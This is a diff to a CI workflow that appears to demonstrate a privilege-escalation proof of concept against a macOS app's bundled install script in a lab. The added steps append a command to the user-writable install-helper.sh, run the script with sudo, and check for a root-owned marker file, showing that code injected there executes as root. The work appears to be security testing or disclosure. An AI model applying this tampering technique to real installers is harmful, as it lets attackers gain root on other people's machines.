@@ -50,10 +50,21 @@ jobs:
           cat sidecar-sha256.txt
           shasum -a 256 wireguard-go
 
+      - name: Tamper the shipped install script itself (user-writable bundle)
+        run: |
+          set -x
+          F="/tmp/lab/ARES Shield.app/Contents/Resources/install-helper.sh"
+          ls -la "$F"
+          shasum -a 256 "$F"
+          echo "echo \"script_tamper_uid=$(id -u) script_tamper_user=$(id -un)\" >> /var/tmp/ares-script-root.txt" >> "$F"
+          tail -3 "$F"
+          shasum -a 256 "$F"
+
       - name: Run the osascript fallback payload with admin privileges
         run: |
           set -x
           sudo bash "/tmp/lab/ARES Shield.app/Contents/Resources/install-helper.sh" ; echo "installer_exit=$?"
+          echo "--- marker from tampered script:"; sudo cat /var/tmp/ares-script-root.txt || echo "NO_SCRIPT_MARKER"
 
       - name: Verify what landed as root
         run: |
